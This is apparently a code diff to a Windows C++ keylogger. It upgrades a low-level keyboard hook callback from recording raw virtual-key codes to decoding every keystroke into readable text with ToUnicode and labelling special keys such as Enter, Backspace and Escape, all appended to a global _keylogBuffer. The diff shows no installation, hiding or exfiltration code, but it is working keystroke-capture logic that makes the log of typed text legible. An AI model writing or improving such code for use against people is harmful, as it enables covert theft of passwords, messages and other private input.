@@ -9,11 +9,71 @@
 static HHOOK       _hook   = nullptr;
 static std::string _keylogBuffer = "";
 
+// static LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
+// {
+//     if (nCode >= 0 && wParam == WM_KEYDOWN) {
+//         KBDLLHOOKSTRUCT* kb = reinterpret_cast<KBDLLHOOKSTRUCT*>(lParam);
+//         _keylogBuffer += "[" + std::to_string(kb->vkCode) + "]";
+//     }
+//     return CallNextHookEx(_hook, nCode, wParam, lParam);
+// }
+
+
 static LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
 {
     if (nCode >= 0 && wParam == WM_KEYDOWN) {
         KBDLLHOOKSTRUCT* kb = reinterpret_cast<KBDLLHOOKSTRUCT*>(lParam);
-        _keylogBuffer += "[" + std::to_string(kb->vkCode) + "]";
+        DWORD vkCode = kb->vkCode;
+
+        BYTE keyState[256];
+        GetKeyboardState(keyState);
+
+        WCHAR buffer[5] = {0};
+        int result = ToUnicode(vkCode, kb->scanCode,
+                               keyState, buffer, 4, 0);
+
+        if (result > 0) {
+            
+            char charBuf[8] = {0};
+            WideCharToMultiByte(CP_UTF8, 0, buffer, result,
+                                charBuf, sizeof(charBuf), NULL, NULL);
+            _keylogBuffer += std::string(charBuf);
+        } else {
+            switch (vkCode) {
+                case VK_RETURN:  _keylogBuffer += "[ENTER]\n"; break;
+                case VK_SPACE:   _keylogBuffer += " ";         break;
+                case VK_BACK:    _keylogBuffer += "[BACK]";    break;
+                case VK_TAB:     _keylogBuffer += "[TAB]";     break;
+                case VK_SHIFT:   break;
+                case VK_LSHIFT:  break;  // ← 160
+                case VK_RSHIFT:  break;  // ← 161
+                case VK_CONTROL: break;
+                case VK_LCONTROL: break; // ← 162
+                case VK_RCONTROL: break; // ← 163
+                case VK_MENU:    break;
+                case VK_LMENU:   break;  // ← Alt
+                case VK_RMENU:   break;
+                case VK_CAPITAL: break;
+                case VK_ESCAPE:  _keylogBuffer += "[ESC]"; break;
+                case VK_DELETE:  _keylogBuffer += "[DEL]"; break;
+                case VK_LEFT:    break;
+                case VK_RIGHT:   break;
+                case VK_UP:      break;
+                case VK_DOWN:    break;
+                case VK_OEM_PERIOD: _keylogBuffer += "."; break;  
+                case VK_OEM_COMMA:  _keylogBuffer += ","; break;
+                case VK_OEM_MINUS:  _keylogBuffer += "-"; break;  
+                case VK_OEM_PLUS:   _keylogBuffer += "+"; break; 
+                case VK_OEM_1:      _keylogBuffer += ";"; break; 
+                case VK_OEM_2:      _keylogBuffer += "/"; break;  
+                case VK_OEM_7:      _keylogBuffer += "'"; break; 
+                default:
+                    
+                    if (vkCode < 200)
+                        _keylogBuffer += "[" + std::to_string(vkCode) + "]";
+                    break;
+            }
+        }
     }
     return CallNextHookEx(_hook, nCode, wParam, lParam);
 }
